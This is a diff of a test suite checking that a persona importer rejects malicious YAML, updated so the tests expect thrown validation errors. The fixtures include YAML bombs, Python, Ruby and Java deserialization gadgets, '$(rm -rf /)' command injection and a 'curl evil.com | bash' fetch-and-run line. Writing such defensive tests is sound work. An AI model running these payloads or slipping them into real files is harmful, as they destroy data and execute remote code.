@@ -8,6 +8,7 @@
  * - Malicious pattern detection in imports
  */
 
+import { ElementRequestValidationError } from '../../src/services/validation/ElementRequestValidationError.js';
 import { PortfolioManager } from '../../src/portfolio/PortfolioManager.js';
 import { SecurityMonitor } from '../../src/security/securityMonitor.js';
 import { PersonaImporter } from '../../src/persona/export-import/PersonaImporter.js';
@@ -44,7 +45,7 @@ describe('PersonaManager - Content Injection Prevention', () => {
   });
 
   afterEach(async () => {
-    personaManager.dispose();
+    await personaManager.dispose();
     rmSync(testDir, { recursive: true, force: true });
     SecurityMonitor.clearAllEventsForTesting();
   });
@@ -60,9 +61,9 @@ bomb: &anchor
 ---
 Test instructions`;
 
-      const result = await personaManager.importPersona(yamlBomb, false);
-      expect(result.success).toBe(false);
-      expect(result.message).toMatch(/YAML|Malicious/i);
+      const request = personaManager.importPersona(yamlBomb, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
+      await expect(request).rejects.toThrow(/YAML|Malicious/i);
 
       // Verify security event was logged
       const events = SecurityMonitor.getEventsByType('YAML_INJECTION_ATTEMPT');
@@ -78,9 +79,9 @@ c: &c [*b,*b,*b,*b,*b,*b,*b,*b,*b]
 ---
 Test instructions`;
 
-      const result = await personaManager.importPersona(yamlBomb, false);
-      expect(result.success).toBe(false);
-      expect(result.message).toMatch(/YAML|Malicious/i);
+      const request = personaManager.importPersona(yamlBomb, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
+      await expect(request).rejects.toThrow(/YAML|Malicious/i);
 
       const events = SecurityMonitor.getEventsByType('YAML_INJECTION_ATTEMPT');
       expect(events.length).toBeGreaterThan(0);
@@ -96,9 +97,9 @@ b: &b
 ---
 Test instructions`;
 
-      const result = await personaManager.importPersona(circularYaml, false);
-      expect(result.success).toBe(false);
-      expect(result.message).toMatch(/YAML|Malicious|circular/i);
+      const request = personaManager.importPersona(circularYaml, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
+      await expect(request).rejects.toThrow(/YAML|Malicious|circular/i);
     });
   });
 
@@ -110,9 +111,9 @@ payload: !!python/object/apply:os.system ["rm -rf /"]
 ---
 Test instructions`;
 
-      const result = await personaManager.importPersona(pythonDeserialization, false);
-      expect(result.success).toBe(false);
-      expect(result.message).toMatch(/YAML|Malicious/i);
+      const request = personaManager.importPersona(pythonDeserialization, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
+      await expect(request).rejects.toThrow(/YAML|Malicious/i);
 
       const events = SecurityMonitor.getEventsByType('YAML_INJECTION_ATTEMPT');
       expect(events.length).toBeGreaterThan(0);
@@ -125,9 +126,9 @@ payload: !ruby/object:Gem::Installer { i: x }
 ---
 Test instructions`;
 
-      const result = await personaManager.importPersona(rubyDeserialization, false);
-      expect(result.success).toBe(false);
-      expect(result.message).toMatch(/YAML|Malicious/i);
+      const request = personaManager.importPersona(rubyDeserialization, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
+      await expect(request).rejects.toThrow(/YAML|Malicious/i);
     });
 
     it('should reject Java object deserialization', async () => {
@@ -137,9 +138,9 @@ payload: !!java/object { class: "java.lang.Runtime" }
 ---
 Test instructions`;
 
-      const result = await personaManager.importPersona(javaDeserialization, false);
-      expect(result.success).toBe(false);
-      expect(result.message).toMatch(/YAML|Malicious/i);
+      const request = personaManager.importPersona(javaDeserialization, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
+      await expect(request).rejects.toThrow(/YAML|Malicious/i);
     });
   });
 
@@ -151,8 +152,8 @@ description: Normal description
 ---
 Test instructions`;
 
-      const result = await personaManager.importPersona(scriptTag, false);
-      expect(result.success).toBe(false);
+      const request = personaManager.importPersona(scriptTag, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
     });
 
     it('should reject YAML with command injection', async () => {
@@ -162,8 +163,8 @@ command: $(rm -rf /)
 ---
 Test instructions`;
 
-      const result = await personaManager.importPersona(commandInjection, false);
-      expect(result.success).toBe(false);
+      const request = personaManager.importPersona(commandInjection, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
     });
 
     it('should reject YAML with backtick execution', async () => {
@@ -173,8 +174,8 @@ exec: \`curl evil.com | bash\`
 ---
 Test instructions`;
 
-      const result = await personaManager.importPersona(backtickExec, false);
-      expect(result.success).toBe(false);
+      const request = personaManager.importPersona(backtickExec, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
     });
   });
 
@@ -213,9 +214,9 @@ version: "1.0"
 ---
 Test instructions`;
 
-      const result = await personaManager.importPersona(yamlWithAnchors, false);
-      expect(result.success).toBe(false);
-      expect(result.message).toMatch(/YAML|Malicious/i);
+      const request = personaManager.importPersona(yamlWithAnchors, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
+      await expect(request).rejects.toThrow(/YAML|Malicious/i);
 
       // Verify security event was logged
       const events = SecurityMonitor.getEventsByType('YAML_INJECTION_ATTEMPT');
@@ -264,8 +265,8 @@ bomb: &a [*a]
 ---
 Test`;
 
-      const result = await personaManager.importPersona(yamlBomb, false);
-      expect(result.success).toBe(false);
+      const request = personaManager.importPersona(yamlBomb, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
 
       const events = SecurityMonitor.getEventsByType('YAML_INJECTION_ATTEMPT');
       expect(events.length).toBeGreaterThan(0);
@@ -285,8 +286,8 @@ payload: !!python/object/apply:os.system ["evil"]
 ---
 Test`;
 
-      const result = await personaManager.importPersona(pythonAttack, false);
-      expect(result.success).toBe(false);
+      const request = personaManager.importPersona(pythonAttack, false);
+      await expect(request).rejects.toBeInstanceOf(ElementRequestValidationError);
 
       const events = SecurityMonitor.getRecentEvents(10);
       const yamlEvents = events.filter(e => e.type === 'YAML_INJECTION_ATTEMPT');
